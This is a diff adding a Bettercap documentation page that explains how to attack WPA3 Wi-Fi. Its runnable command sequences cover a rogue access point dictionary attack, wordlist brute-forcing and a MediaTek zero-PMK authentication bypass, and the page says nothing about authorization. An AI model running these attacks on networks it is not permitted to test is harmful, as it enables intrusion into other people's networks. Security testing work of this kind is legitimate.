@@ -1,0 +1,180 @@
+---
+title: "How to Attack WPA3: SAE, PMF and What Works"
+description: "Test WPA3 targets with Bettercap: online SAE dictionary via wifi.rogue, wifi.bruteforce and MediaTek SAEnguine, with realistic limits and PMF notes."
+sidebar:
+  hidden: true
+howto:
+  category: wifi
+  kind: procedure
+  modules: [wifi, wifi.rogue, wifi.bruteforce, wifi.saenguine]
+  difficulty: advanced
+  time: "30 min"
+  duration: PT30M
+  requirements:
+    - Linux host with a monitor-mode Wi-Fi adapter that can inject frames
+    - Wordlist for online tests
+    - MediaTek-based access point for the SAEnguine path
+  reference: Bettercap 2.43.0
+  order: 70
+  steps:
+    - name: Step 1 — Recon the target and confirm PMF and SAE
+      text: Start wifi.recon, list access points with wifi.show and confirm the target advertises WPA3 or WPA2/WPA3 transition with PMF enabled.
+    - name: Step 2 — Run an online SAE dictionary with the rogue AP
+      text: Stop recon, configure wifi.rogue with encryption wpa3 and a wordlist, start the rogue AP and let clients test one password per SAE exchange.
+    - name: Step 3 — Stop on wifi.rogue.wpa3.success
+      text: Register an events.on trigger so the rogue AP stops when a password succeeds, and check events.show for the success record.
+    - name: Step 4 — Run wifi.bruteforce with the raw backend
+      text: Stop the rogue AP, set the target and wordlist, select the raw backend and start wifi.bruteforce, which supports WPA3-SAE authentication in Go.
+    - name: Step 5 — Use the MediaTek SAEnguine zero-PMK chain
+      text: Against a MediaTek access point, stop recon and run wifi.saenguine on its ESSID or BSSID to attempt the zero-PMK authentication bypass.
+    - name: Step 6 — Tune attempts and stop cleanly
+      text: Adjust workers, timeout and stop_at_first or SAEnguine retries and clock window, then stop any running attack before switching paths.
+---
+
+WPA3 replaces the WPA2 PSK handshake with Simultaneous Authentication of Equals (SAE), which does not yield an offline-crackable 22000 hash from a captured exchange. A WPA3-only SAE handshake is not converted to a WPA2 22000 hash, and `hcxpcapngtool` ignores those exchanges. WPA3 also makes 802.11w Protected Management Frames mandatory, so forged deauthentication frames are dropped and `wifi.deauth` usually fails.
+
+Bettercap offers three practical paths. `wifi.rogue` with `wifi.rogue.encryption wpa3` acts as an SAE access point and runs an online dictionary attempt against clients that connect, one password per exchange. `wifi.bruteforce` supports WPA3-SAE with its raw backend or delegates to `wpa_supplicant`. On MediaTek access points, `wifi.saenguine` runs a zero-PMK authentication bypass chain. All rely on online interaction, so success depends on client behavior, wordlist reachability and the target implementation.
+
+The rogue AP and SAEnguine are Linux-only, and the rogue AP needs an injecting radio. Recon, bruteforce, rogue and SAEnguine are mutually exclusive on one radio. Replace the example SSID `CorpWiFi`, BSSID and wordlist path with your target values.
+
+## Step 1 — Recon the target and confirm PMF and SAE
+
+Start recon and list access points. Record the target's BSSID, channel and encryption; WPA3-only and WPA2/WPA3 transition networks use SAE. The rogue AP path also needs a client that will try to join the impersonated SSID.
+
+**Shell**
+```bash
+sudo bettercap
+```
+
+**Bettercap session**
+```text
+set wifi.interface wlan0
+wifi.recon on
+wifi.show
+```
+
+Replace `wlan0` with your interface or USB selector. If the network is WPA2 without PMF, use the handshake or PMKID workflow instead.
+
+**Checkpoint:** you have the target BSSID, channel and encryption and know whether SAE and PMF are in use.
+
+## Step 2 — Run an online SAE dictionary with the rogue AP
+
+Stop recon and configure the rogue AP to advertise WPA3 on the target SSID. With `wifi.rogue.wpa3.wordlist` set, each SAE exchange tests one wordlist password and the client keeps retrying. The client must probe for or select the SSID; the [rogue AP guide](/how-to/wifi/rogue-ap-karma-mana/) covers KARMA and pool settings.
+
+**Bettercap session**
+```text
+wifi.recon off
+set wifi.rogue.ssid CorpWiFi
+set wifi.rogue.encryption wpa3
+set wifi.rogue.wpa3.wordlist /usr/share/wordlists/rockyou.txt
+wifi.rogue on
+```
+
+Replace `CorpWiFi` with the target SSID and the wordlist with a local file.
+
+**Checkpoint:** `wifi.rogue show` reports the SAE rogue AP running and clients attempt WPA3 association.
+
+## Step 3 — Stop on wifi.rogue.wpa3.success
+
+A successful SAE exchange emits `wifi.rogue.wpa3.success` with the password. Register a trigger before the attack so the rogue AP stops on success, then inspect the event stream for the result.
+
+**Bettercap session**
+```text
+events.on wifi.rogue.wpa3.success "wifi.rogue off"
+events.show 20
+```
+
+If no exchanges appear, no client is attempting SAE against the rogue AP. If exchanges appear but no success event fires, the password was not reached or the client stopped retrying.
+
+**Checkpoint:** a `wifi.rogue.wpa3.success` event appears and `wifi.rogue off` runs, or repeated SAE attempts appear without a match.
+
+## Step 4 — Run wifi.bruteforce with the raw backend
+
+`wifi.bruteforce` tests a wordlist against a target access point. The default `raw` backend performs 802.11 authentication in Go from the monitor interface and supports WEP, WPA, WPA2 and WPA3-SAE; `wpa_supplicant` connects through the system supplicant (`wpa_supplicant` on Linux, `networksetup` on macOS). Stop the rogue AP first.
+
+**Bettercap session**
+```text
+wifi.rogue off
+set wifi.interface wlan0
+set wifi.bruteforce.target CorpWiFi
+set wifi.bruteforce.wordlist /usr/share/wordlists/rockyou.txt
+set wifi.bruteforce.backend raw
+set wifi.bruteforce.workers 1
+set wifi.bruteforce.timeout 15
+set wifi.bruteforce.stop_at_first true
+wifi.bruteforce on
+```
+
+Targets can be ESSIDs or BSSIDs, comma-separated; an empty target tests every visible access point. On macOS the raw backend needs a USB radio. Success emits `wifi.bruteforce.success`; stop with `wifi.bruteforce off`.
+
+**Checkpoint:** the session logs authentication attempts and either reports a success event or finishes the wordlist.
+
+## Step 5 — Use the MediaTek SAEnguine zero-PMK chain
+
+On MediaTek access points, `wifi.saenguine` runs a zero-PMK chain: clock recovery, association, a WPS-element association bypass, a handshake with a predicted `GenRandom` nonce and an encrypted confirmation. It is Linux-only, needs an injecting radio and takes over the interface, so recon and bruteforce must be off.
+
+**Bettercap session**
+```text
+wifi.recon off
+set wifi.interface wlan0
+set wifi.saenguine.primer auto
+wifi.saenguine CorpWiFi
+```
+
+The target can be an ESSID or a BSSID. By default the session is confirmed with a DHCP lease and ICMP echo requests. The [SAEnguine guide](/how-to/wifi/mediatek-saenguine/) covers modes such as `wps`, `state` and `kick` plus parameters such as `wifi.saenguine.retries`.
+
+**Checkpoint:** SAEnguine completes the zero-key session or logs the failing stage, such as association or clock calibration.
+
+## Step 6 — Tune attempts and stop cleanly
+
+If attempts fail or the target rate-limits, adjust concurrency and timeouts instead of adding workers blindly. `wifi.bruteforce.workers` sets parallel attempts, `wifi.bruteforce.timeout` sets seconds per attempt and `wifi.bruteforce.stop_at_first` stops on the first match. For SAEnguine, widen `wifi.saenguine.retries` and `wifi.saenguine.clock_window`.
+
+**Bettercap session**
+```text
+set wifi.bruteforce.workers 2
+set wifi.bruteforce.timeout 30
+set wifi.bruteforce.stop_at_first true
+wifi.bruteforce off
+set wifi.saenguine.retries 8
+set wifi.saenguine.clock_window 120
+wifi.saenguine stop
+```
+
+Some routers lock out clients after several concurrent attempts. Run Bettercap with `-debug` and keep `wifi.saenguine.silent false` to see progress.
+
+**Checkpoint:** no bruteforce or SAEnguine attack is running before you reconfigure the radio or switch paths.
+
+## What actually works
+
+| Target | Path | Limitation |
+| --- | --- | --- |
+| WPA2-PSK without PMF | Handshake or PMKID capture for offline hashcat | Not WPA3 |
+| WPA3-SAE client | `wifi.rogue.encryption wpa3` plus `wifi.rogue.wpa3.wordlist` | Online only; client must associate and retry |
+| WPA3-SAE access point | `wifi.bruteforce` with raw or `wpa_supplicant` backend | Online attempts; rate limits and timeouts apply |
+| MediaTek access point | `wifi.saenguine` zero-PMK chain | Linux and injection only; depends on chipset behavior |
+| PMF-protected WPA2/WPA3 | No forged deauth | Use rogue AP, online bruteforce or PMKID if returned |
+| WPA3 handshake capture | SAE exchange only | Not converted to a 22000 hash by `hcxpcapngtool` |
+
+## Troubleshooting
+
+| Symptom | Cause | Fix |
+| --- | --- | --- |
+| `wifi.rogue on` says `turn off wifi.recon first` | Recon still owns the radio | Run `wifi.recon off` and stop other radio-owning modules |
+| No SAE attempts on the rogue AP | No client probes the SSID or wordlist path is wrong | Verify SSID, enable loud mode, check `wifi.rogue.wpa3.wordlist` |
+| `wifi.rogue.wpa3.success` never fires | Wordlist exhausted, client stopped retrying, or no exchanges | Check `events.show`, use a targeted wordlist, confirm the client connects |
+| `wifi.bruteforce` runs no attempts | Wrong target, missing wordlist, or backend cannot use the interface | Check `wifi.bruteforce.target`; use `raw` with an injecting radio |
+| SAEnguine fails during association | Clock calibration or retry limit too tight | Increase `wifi.saenguine.retries` and `wifi.saenguine.clock_window` |
+| Deauth does nothing | PMF is mandatory on WPA3 | Use rogue AP, online bruteforce or SAEnguine |
+
+## Related guides
+
+- [How to Set Up a Rogue AP with KARMA and MANA](/how-to/wifi/rogue-ap-karma-mana/)
+- [How to Run SAEnguine Against MediaTek APs](/how-to/wifi/mediatek-saenguine/)
+- [How to Capture a WPA2/WPA3 Handshake](/how-to/wifi/capture-wpa-handshake/)
+- [All Wi-Fi how-tos](/how-to/wifi/)
+
+## Reference
+
+- [Wi-Fi module reference](/modules/wifi/)
+- [Session events and triggers](/modules/core/eventsstream/)
+- [Wi-Fi adapter compatibility](/project/wifi-compatibility/)
